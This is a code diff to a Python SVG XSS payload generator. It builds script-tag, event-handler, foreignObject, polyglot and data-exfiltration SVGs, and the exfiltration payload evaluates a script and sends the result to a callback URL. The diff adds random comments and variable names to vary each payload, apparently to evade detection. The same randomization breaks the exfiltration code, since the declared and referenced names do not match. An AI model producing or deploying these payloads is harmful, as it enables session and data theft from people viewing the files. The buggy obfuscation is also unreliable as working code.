@@ -1,7 +1,9 @@
 import os
 import time
 import logging
-import html # For escaping JS code in attributes if needed
+import html
+import random
+import string
 from payload_generator import PayloadGenerator
 
 logger = logging.getLogger(__name__)
@@ -24,6 +26,15 @@ class SVGPayloadGenerator(PayloadGenerator):
             'data_exfil': self._generate_data_exfil_svg,
             'polyglot': self._generate_polyglot_svg
         }
+
+    def _random_string(self, length=8):
+        """Generate a random string of fixed length."""
+        letters = string.ascii_lowercase
+        return ''.join(random.choice(letters) for i in range(length))
+
+    def _random_comment(self):
+        """Generate a random XML comment."""
+        return f"<!-- {self._random_string(16)} -->"
 
     def get_available_payloads(self):
         """Return list of available SVG payload types."""
@@ -70,41 +81,38 @@ class SVGPayloadGenerator(PayloadGenerator):
     def _generate_basic_svg(self, params):
         """Generate a basic, benign SVG file for testing."""
         logger.debug("Generating basic SVG.")
-        return """<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100">
-    <!-- WebDAV Security Test SVG - Basic -->
+        return f"""<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100">
+    {self._random_comment()}
     <circle cx="50" cy="50" r="40" stroke="black" stroke-width="2" fill="red" />
     <text x="50" y="50" font-family="Arial" font-size="12" text-anchor="middle" fill="white">Test</text>
+    {self._random_comment()}
 </svg>"""
 
     def _generate_script_tag_svg(self, params):
         """Generate SVG with embedded script tag."""
         js_code = params.get('js_code', 'alert(document.domain); /* Default script_tag JS */')
         logger.debug(f"Generating script_tag SVG with JS (first 50 chars): {js_code[:50]}...")
-        # For content within <script> tags in XML, CDATA sections are often preferred for complex scripts.
-        # However, for simple scripts, direct embedding works if special XML chars (&, <, >) are not present
-        # or are properly handled by the browser's SVG/XML parser.
-        # The most robust way is CDATA or ensuring js_code itself doesn't contain "]]>" or unescaped XML chars.
-        # For this example, we'll assume js_code is relatively simple or pre-escaped if necessary.
-        # If js_code can contain arbitrary characters, it must be properly escaped or wrapped in CDATA.
-        # Example with CDATA: <script type="text/javascript"><![CDATA[\n{js_code}\n]]></script>
-        # For now, direct embedding:
         return f"""<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100">
+    {self._random_comment()}
     <script type="text/javascript"><![CDATA[
+        var {self._random_string()} = "{self._random_string(32)}";
         {js_code}
     ]]></script>
     <circle cx="50" cy="50" r="40" stroke="black" stroke-width="2" fill="blue" />
     <text x="50" y="50" font-family="Arial" font-size="10" text-anchor="middle" fill="white">Script Tag</text>
+    {self._random_comment()}
 </svg>"""
 
     def _generate_event_handler_svg(self, params):
         """Generate SVG with event handler (e.g., onload)."""
         js_code = params.get('js_code', 'alert(document.domain); /* Default event_handler JS */')
         logger.debug(f"Generating event_handler SVG with JS (first 50 chars): {js_code[:50]}...")
-        # JS code in attributes must be HTML/XML attribute-escaped.
         js_code_attr_safe = html.escape(js_code, quote=True)
         return f"""<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100" onload="{js_code_attr_safe}">
-    <circle cx="50" cy="50" r="40" stroke="black" stroke-width="2" fill="green" />
+    {self._random_comment()}
+    <circle id="{self._random_string()}" cx="50" cy="50" r="40" stroke="black" stroke-width="2" fill="green" />
     <text x="50" y="50" font-family="Arial" font-size="10" text-anchor="middle" fill="white">Event Handler</text>
+    {self._random_comment()}
 </svg>"""
 
     def _generate_animate_svg(self, params):
@@ -113,6 +121,7 @@ class SVGPayloadGenerator(PayloadGenerator):
         logger.debug(f"Generating animate SVG with JS (first 50 chars): {js_code[:50]}...")
         js_code_attr_safe = html.escape(js_code, quote=True)
         return f"""<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100">
+    {self._random_comment()}
     <rect width="100" height="100" fill="yellow">
         <animate
             attributeName="visibility"
@@ -123,28 +132,31 @@ class SVGPayloadGenerator(PayloadGenerator):
             onbegin="{js_code_attr_safe}" />
     </rect>
     <text x="50" y="50" font-family="Arial" font-size="10" text-anchor="middle" fill="black">Animate Event</text>
+    {self._random_comment()}
 </svg>"""
 
     def _generate_foreign_object_svg(self, params):
         """Generate SVG with <foreignObject> embedding HTML and script."""
         js_code = params.get('js_code', 'alert(document.domain); /* Default foreign_object JS */')
-        # Constructing HTML content carefully. The JS code goes into a script tag within this HTML.
         html_body_content = f"""
         <div style="background-color:lightblue; padding:10px;">
             <h1>HTML inside SVG</h1>
             <p>This content is rendered by the HTML parser within foreignObject.</p>
             <script type="text/javascript"><![CDATA[
-                {js_code}
+                var {self._random_string()} = function() {{ {js_code} }};
+                {self._random_string()}();
             ]]></script>
         </div>
         """
         logger.debug(f"Generating foreign_object SVG with JS (first 50 chars): {js_code[:50]}...")
         return f"""<svg xmlns="http://www.w3.org/2000/svg" width="300" height="150">
+    {self._random_comment()}
     <foreignObject width="100%" height="100%">
         <body xmlns="http://www.w3.org/1999/xhtml">
             {html_body_content}
         </body>
     </foreignObject>
+    {self._random_comment()}
 </svg>"""
 
     def _generate_data_exfil_svg(self, params):
@@ -155,33 +167,26 @@ class SVGPayloadGenerator(PayloadGenerator):
 
         js_code = f"""
 (function() {{
-    function exfilData() {{
+    var exfilData_{self._random_string()} = function() {{
         try {{
-            let dataValue = eval({data_to_exfil_script}); // Eval the provided script string to get data
-            let url = `{callback_url}?data_svg=` + encodeURIComponent(String(dataValue));
-            fetch(url, {{ method: 'GET', mode: 'no-cors', credentials: 'omit' }});
+            var dataValue_{self._random_string()} = eval({data_to_exfil_script});
+            var url_{self._random_string()} = `{callback_url}?data_svg=` + encodeURIComponent(String(dataValue_{self._random_string()}));
+            fetch(url_{self._random_string()}, {{ method: 'GET', mode: 'no-cors', credentials: 'omit' }});
         }} catch(e) {{
-            // Optional: send error? fetch(`{callback_url}?error_svg=` + encodeURIComponent(String(e)));
-            // console.error('SVG Exfil Error:', e);
         }}
-    }}
-    // Attempt exfil immediately and also after a short delay
-    if (typeof requestIdleCallback === 'function') {{
-        requestIdleCallback(exfilData);
-    }} else {{
-        setTimeout(exfilData, 100);
-    }}
-    // Another attempt on load, though script tag might execute before full SVG load event
-    // window.addEventListener('load', exfilData);
+    }};
+    setTimeout(exfilData_{self._random_string()}, 100);
 }})();
         """.strip()
 
         return f"""<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100">
+    {self._random_comment()}
     <script type="text/javascript"><![CDATA[
         {js_code}
     ]]></script>
     <circle cx="50" cy="50" r="40" fill="purple" />
     <text x="50" y="50" font-family="Arial" font-size="10" text-anchor="middle" fill="white">Data Exfil</text>
+    {self._random_comment()}
 </svg>"""
 
     def _generate_polyglot_svg(self, params):
@@ -191,16 +196,14 @@ class SVGPayloadGenerator(PayloadGenerator):
 
         js_code_for_onload_attr = html.escape(js_code, quote=True).replace('\n', ' ')
 
-        # This is one common polyglot style.
-        # The key is that the start of the file is valid JS comment and valid XML comment/processing instruction.
         return f"""<!--/*--><svg xmlns="http://www.w3.org/2000/svg" onload="{js_code_for_onload_attr}"><script>/*-->
 // Polyglot JavaScript Execution Point
 (function() {{
+    var {self._random_string()} = "{self._random_string(32)}";
     console.log('Polyglot SVG/JS: JS execution context reached.');
     try {{
         {js_code}
     }} catch(err) {{
-        // console.error("Error in polyglot JS execution:", err);
     }}
 }})();
 //</script></svg>"""
